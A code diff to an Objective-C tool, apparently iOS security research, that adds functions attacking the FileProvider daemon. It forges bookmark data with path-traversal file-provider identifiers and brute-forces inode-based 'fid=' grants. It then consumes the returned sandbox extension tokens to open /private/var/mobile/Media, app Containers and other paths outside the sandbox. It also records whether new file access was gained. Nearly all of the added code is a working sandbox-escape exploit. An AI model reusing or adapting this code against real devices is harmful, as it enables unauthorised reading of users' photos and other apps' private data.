@@ -470,6 +470,9 @@ NSDictionary *hd_grant(NSString *path) {
               @"after": after };
 }
 
+
+
+
 NSDictionary *hd_identity(void) {
     struct utsname u;
     uname(&u);
@@ -493,6 +496,7 @@ NSDictionary *hd_identity(void) {
 }
 
 #pragma mark - synchronous bookmark resolution
+
 
 /// One synchronous resolveBookmarkData: round trip against the live proxy.
 static BOOL ResolveOnceTimeoutOnProxy(id proxy, NSData *bm, NSString **outURL, NSData **outScope,
@@ -753,8 +757,10 @@ static NSData *RebuildWithKey(NSData *src, uint32_t key, NSData *newRec,
 /// Resolve and report which URL came back - the whole point of the swap tests is WHICH
 /// path the daemon hands back, not merely whether it succeeded.
 
+
 /// Swap one `fp:` identifier's item component, keeping everything else - including the
 /// 32-byte base64 prefix - byte for byte.
+
 
 static NSString *FPIDMake(NSString *blob, NSString *provider, NSString *domain, NSString *item) {
     return [NSString stringWithFormat:@"fp:/%@/%@/%@/%@", blob, provider, domain, item];
@@ -897,6 +903,7 @@ static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain) 
     return YES;
 }
 
+
 static NSDictionary *ProbeProviderDomainTimeout(NSString *prov, NSString *domOverride,
                                                 NSString *item, NSTimeInterval timeout) {
     NSData *bm; NSString *blob, *dom;
@@ -997,4 +1004,298 @@ NSDictionary *hd_fid_grant(NSString *path) {
     BOOL ok = [r[@"state"] isEqualToString:@"granted"];
     return @{ @"ok": @(ok), @"path": path, @"ino": ino,
               @"resolved": r[@"path"] ?: @"", @"tokenClass": r[@"tokenClass"] ?: @"none",
-              @"tokenBytes": r
+              @"tokenBytes": r[@"tokenBytes"] ?: @0, @"writable": r[@"writable"] ?: @NO,
+              @"entries": r[@"entries"] ?: @(-1),
+              @"stage": ok ? @"done" : @"refused", @"detail": r[@"error"] ?: @"" };
+}
+
+/// Grant one inode through the LocalStorage fid= namespace. On success the scope is
+/// consumed inside ProbeProviderDomain, so the path is openable process-wide afterwards.
+static NSDictionary *GrantFid(unsigned long long ino) {
+    return ProbeProviderDomain(@"com.apple.FileProvider.LocalStorage", @"",
+                               [NSString stringWithFormat:@"fid=%llu", ino]);
+}
+
+static unsigned long long ResolveInodeByWalk(NSString *path) {
+    NSDictionary<NSString *, NSNumber *> *map = BuildInoMap();
+    NSNumber *known = map[path];
+    if (known) return known.unsignedLongLongValue;
+
+    NSArray<NSString *> *comps = path.pathComponents;   // "/","private","var","mobile",...
+    NSString *anchor = nil; unsigned long long anchorIno = 0; NSUInteger anchorIdx = 0;
+
+    // Deepest ancestor already in the sweep map.
+    for (NSInteger i = (NSInteger)comps.count - 1; i >= 1; i--) {
+        NSString *a = [NSString pathWithComponents:
+                       [comps subarrayWithRange:NSMakeRange(0, (NSUInteger)i)]];
+        NSNumber *n = map[a];
+        if (n) { anchor = a; anchorIno = n.unsignedLongLongValue; anchorIdx = (NSUInteger)i; break; }
+    }
+    // Bootstrap from the Data-volume home if nothing above the leaf was swept.
+    if (!anchor) {
+        for (NSString *boot in @[@"/private/var/mobile", @"/private/var"]) {
+            if (![path hasPrefix:boot]) continue;
+            for (unsigned long long i = 1; i <= 512; i++) {
+                NSDictionary *r = GrantFid(i);
+                if ([r[@"state"] isEqualToString:@"granted"] && [r[@"path"] isEqualToString:boot]) {
+                    anchor = boot; anchorIno = i; anchorIdx = boot.pathComponents.count; break;
+                }
+            }
+            if (anchor) break;
+        }
+    }
+    if (!anchor) return 0;
+
+    unsigned long long curIno = anchorIno;
+    NSString *curPath = anchor;
+    for (NSUInteger i = anchorIdx; i < comps.count; i++) {
+        NSString *want = comps[i];
+        if (![GrantFid(curIno)[@"state"] isEqualToString:@"granted"]) return 0;
+        DIR *d = opendir(curPath.fileSystemRepresentation);
+        if (!d) return 0;
+        unsigned long long next = 0;
+        struct dirent *e;
+        while ((e = readdir(d))) {
+            if (!strcmp(e->d_name, want.fileSystemRepresentation)) { next = e->d_ino; break; }
+        }
+        closedir(d);
+        if (!next) return 0;
+        curIno = next;
+        curPath = [curPath stringByAppendingPathComponent:want];
+        // Deliberately not caching into gInoOf: after BuildInoMap publishes it, the map is
+        // read concurrently by hd_fid_grant on other tasks, and writing it
+        // here would be a mutation-during-read abort. Re-walking a shared parent is cheap.
+    }
+    return curIno;
+}
+
+
+#pragma mark - bookmark diagnostics
+
+/// Helper: collect every TOC key and its record bytes from a bookmark.
+static NSDictionary<NSNumber *, NSArray *> *BMAllKeys(NSData *bm) {
+    NSMutableDictionary *out = [NSMutableDictionary dictionary];
+    BOOL ok = YES;
+    uint32_t hdr = BMRead32(bm, 12, &ok);
+    if (!ok || hdr < 16 || hdr > bm.length) return out;
+    uint32_t tocOff = BMRead32(bm, hdr, &ok);
+    int guard = 0;
+    while (tocOff && ok && guard++ < 8) {
+        NSUInteger t = hdr + tocOff;
+        uint32_t next = BMRead32(bm, t + 12, &ok);
+        uint32_t count = BMRead32(bm, t + 16, &ok);
+        if (!ok || count > 256) break;
+        for (uint32_t i = 0; i < count; i++) {
+            NSUInteger e = t + 20 + i * 12;
+            uint32_t key = BMRead32(bm, e, &ok);
+            (void)BMRead32(bm, e + 4, &ok);
+            if (!ok) break;
+            uint32_t type = 0;
+            NSData *rec = BMRecordFor(bm, key, &type);
+            if (rec) out[@(key)] = @[@(type), rec];
+        }
+        tocOff = next;
+    }
+    return out;
+}
+
+#pragma mark - reply bookmark, wrapper, and error shape
+
+static id ErrorValueDescription(id value) {
+    if (!value) return [NSNull null];
+    if ([value isKindOfClass:NSURL.class]) return [value path] ?: [value absoluteString];
+    if ([value isKindOfClass:NSData.class])
+        return [NSString stringWithFormat:@"<NSData %lu bytes>", (unsigned long)[value length]];
+    if ([value isKindOfClass:NSString.class] || [value isKindOfClass:NSNumber.class]) return value;
+    if ([value isKindOfClass:NSError.class])
+        return [NSString stringWithFormat:@"NSError %@ %ld", [value domain], (long)[value code]];
+    NSString *description = [[value description] ?: @"<nil>" copy];
+    return description.length <= 1000 ? description : [description substringToIndex:1000];
+}
+
+static NSArray<NSDictionary *> *ErrorChain(NSError *error) {
+    NSMutableArray<NSDictionary *> *chain = [NSMutableArray array];
+    NSError *current = error;
+    for (NSUInteger depth = 0; current && depth < 8; depth++) {
+        NSMutableDictionary *info = [NSMutableDictionary dictionary];
+        for (id key in current.userInfo) {
+            id value = current.userInfo[key];
+            info[[key description]] = [key isEqual:NSUnderlyingErrorKey]
+                ? ErrorValueDescription(value) : ErrorValueDescription(value);
+        }
+        [chain addObject:@{
+            @"domain": current.domain,
+            @"code": @(current.code),
+            @"userInfo": info,
+        }];
+        current = current.userInfo[NSUnderlyingErrorKey];
+        if (![current isKindOfClass:NSError.class]) break;
+    }
+    return chain;
+}
+
+static NSArray<NSString *> *BookmarkKeySummary(NSData *bm) {
+    NSDictionary<NSNumber *, NSArray *> *keys = BMAllKeys(bm);
+    NSMutableArray<NSString *> *out = [NSMutableArray array];
+    for (NSNumber *key in [keys.allKeys sortedArrayUsingSelector:@selector(compare:)]) {
+        NSArray *record = keys[key];
+        [out addObject:[NSString stringWithFormat:@"0x%04x/0x%04x/%lu",
+            key.unsignedIntValue, [record[0] unsignedIntValue],
+            (unsigned long)[record[1] length]]];
+    }
+    return out;
+}
+
+static NSDictionary *ReplyShapeResolveWithReplyTimeout(NSData *bm, NSString *label, NSData **outReply,
+                                                        NSTimeInterval timeout, BOOL releaseScopes) {
+    if (!bm.length) return @{ @"label": label, @"state": @"no-bookmark" };
+    __block id wrapper = nil;
+    __block NSData *reply = nil;
+    __block NSError *replyError = nil;
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
+        wrapper = w;
+        reply = b;
+        replyError = e;
+        dispatch_semaphore_signal(sem);
+    }];
+    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
+            (int64_t)(timeout * NSEC_PER_SEC))) != 0)
+        return @{ @"label": label, @"state": @"timeout" };
+
+    NSData *scope = nil, *promiseScope = nil, *originalScope = nil;
+    NSString *url = nil, *promiseURL = nil, *originalURL = nil;
+    id originalWrapper = nil;
+    @try {
+        scope = [wrapper valueForKey:@"scope"];
+        url = [[wrapper valueForKey:@"url"] path];
+        promiseScope = [wrapper valueForKey:@"promiseScope"];
+        promiseURL = [[wrapper valueForKey:@"promiseURL"] path];
+        originalWrapper = [wrapper valueForKey:@"originalDocumentURLWrapper"];
+        originalScope = [originalWrapper valueForKey:@"scope"];
+        originalURL = [[originalWrapper valueForKey:@"url"] path];
+    } @catch (NSException *ex) {
+        return @{ @"label": label, @"state": @"kvc-error", @"error": ex.reason };
+    }
+
+    NSData *replyFPIDData = BMRecordFor(reply, 0x2070, NULL);
+    NSString *replyFPID = replyFPIDData.length
+        ? [[NSString alloc] initWithData:replyFPIDData encoding:NSUTF8StringEncoding] : nil;
+    NSData *inputFPIDData = BMRecordFor(bm, 0x2070, NULL);
+    NSString *inputFPID = inputFPIDData.length
+        ? [[NSString alloc] initWithData:inputFPIDData encoding:NSUTF8StringEncoding] : nil;
+    char magic[5] = {0};
+    if (reply.length >= 4) [reply getBytes:magic range:NSMakeRange(0, 4)];
+
+    NSMutableDictionary *row = [NSMutableDictionary dictionaryWithDictionary:@{
+        @"label": label,
+        @"state": wrapper ? @"wrapper" : @"refused",
+        @"error": replyError.localizedDescription ?: @"",
+        @"errorChain": ErrorChain(replyError),
+        @"wrapperClass": wrapper ? NSStringFromClass([wrapper class]) : @"",
+        @"url": NormalizedPrivatePath(url),
+        @"tokenClass": TokenClass(scope),
+        @"tokenBytes": @(scope.length),
+        @"tokenPreview": TokenPreview(scope),
+        @"promiseURL": NormalizedPrivatePath(promiseURL),
+        @"promiseBytes": @(promiseScope.length),
+        @"originalURL": NormalizedPrivatePath(originalURL),
+        @"originalBytes": @(originalScope.length),
+        @"inputBytes": @(bm.length),
+        @"inputFPID": inputFPID ?: @"",
+        @"inputKeys": BookmarkKeySummary(bm),
+        @"replyBytes": @(reply.length),
+        @"replyPresent": @(reply != nil),
+        @"replyEqualsInput": @([reply isEqualToData:bm]),
+        @"replyMagic": reply.length >= 4 ? @(magic) : @"",
+        @"replyFPID": replyFPID ?: @"",
+        @"replyRootFlagBytes": @(BMRecordFor(reply, 0x2030, NULL).length),
+        @"replyNestedVolumeBytes": @(BMRecordFor(reply, 0x2040, NULL).length),
+        @"replyKeys": BookmarkKeySummary(reply),
+    }];
+    if (outReply) *outReply = reply;
+    int releaseErrors = 0;
+    if (scope.length) {
+        int64_t handle = ConsumeScope(scope);
+        if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
+    }
+    if (promiseScope.length) {
+        int64_t handle = ConsumeScope(promiseScope);
+        if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
+    }
+    if (originalScope.length) {
+        int64_t handle = ConsumeScope(originalScope);
+        if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
+    }
+    if (releaseScopes) row[@"releaseErrorCount"] = @(releaseErrors);
+    return row;
+}
+
+static NSDictionary *ReplyShapeResolveWithReply(NSData *bm, NSString *label, NSData **outReply) {
+    return ReplyShapeResolveWithReplyTimeout(bm, label, outReply, 5, NO);
+}
+
+static NSDictionary *ReplyShapeResolve(NSData *bm, NSString *label) {
+    return ReplyShapeResolveWithReply(bm, label, NULL);
+}
+
+#pragma mark - relative path traversal probes
+
+static NSDictionary *TraversalResolve(NSData *carrier, NSString *blob, NSString *item, NSString *expectedPath) {
+    NSString *fpid = FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider", @"", item);
+    NSString *err = nil;
+    NSData *forged = RebuildWithKey(carrier, 0x2070,
+        [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101, NO, &err);
+    int beforeFD = expectedPath.length ? open(expectedPath.fileSystemRepresentation, O_RDONLY) : -1;
+    int beforeError = beforeFD < 0 ? errno : 0;
+    if (beforeFD >= 0) close(beforeFD);
+    NSMutableDictionary *row = [ReplyShapeResolve(forged, item) mutableCopy];
+    NSString *standardized = NormalizedPrivatePath([row[@"url"] stringByStandardizingPath]);
+    BOOL urlMatches = expectedPath.length && [standardized isEqualToString:expectedPath];
+    NSString *target = expectedPath.length ? expectedPath : row[@"url"];
+    int afterFD = target.length ? open(target.fileSystemRepresentation, O_RDONLY) : -1;
+    int afterError = afterFD < 0 ? errno : 0;
+    unsigned long long afterIno = 0;
+    if (afterFD >= 0) {
+        struct stat st;
+        if (fstat(afterFD, &st) == 0) afterIno = st.st_ino;
+        close(afterFD);
+    }
+    row[@"expectedPath"] = expectedPath ?: @"";
+    row[@"standardizedResolvedPath"] = standardized ?: @"";
+    row[@"urlMatches"] = @(urlMatches);
+    row[@"beforeOpenError"] = @(beforeError);
+    row[@"afterOpenError"] = @(afterError);
+    row[@"afterInode"] = @(afterIno);
+    row[@"newOpenAccess"] = @(expectedPath.length && urlMatches && beforeFD < 0 && afterFD >= 0);
+    row[@"bytesRead"] = @0;
+    return row;
+}
+
+NSDictionary *hd_photos_grant(NSString *path) {
+    NSString *mediaRoot = @"/private/var/mobile/Media";
+    NSString *containersRoot = @"/private/var/mobile/Containers";
+    NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
+    if (!gProxy) hd_connect();
+    NSData *carrier = nil;
+    NSString *blob = nil, *domain = nil;
+    if (!FPCarrier(&carrier, &blob, &domain)) return @{ @"ok": @NO, @"error": @"no carrier" };
+
+    // Containers is reached by climbing one level less than Media.
+    NSString *item = nil;
+    if ([canonical isEqualToString:mediaRoot] || [canonical hasPrefix:[mediaRoot stringByAppendingString:@"/"]]) {
+        item = @"../../../../../Media";
+        if (canonical.length > mediaRoot.length)
+            item = [item stringByAppendingString:[canonical substringFromIndex:mediaRoot.length]];
+    } else if ([canonical hasPrefix:[containersRoot stringByAppendingString:@"/"]]) {
+        item = [@"../../../../" stringByAppendingString:[canonical substringFromIndex:containersRoot.length + 1]];
+    } else {
+        return @{ @"ok": @NO, @"error": @"path must be under /private/var/mobile/Media or /private/var/mobile/Containers" };
+    }
+
+    NSMutableDictionary *result = [TraversalResolve(carrier, blob, item, canonical) mutableCopy];
+    result[@"ok"] = @([result[@"state"] isEqualToString:@"wrapper"] &&
+                      [result[@"urlMatches"] boolValue] && [result[@"afterOpenError"] intValue] == 0);
+    return result;
+}
+
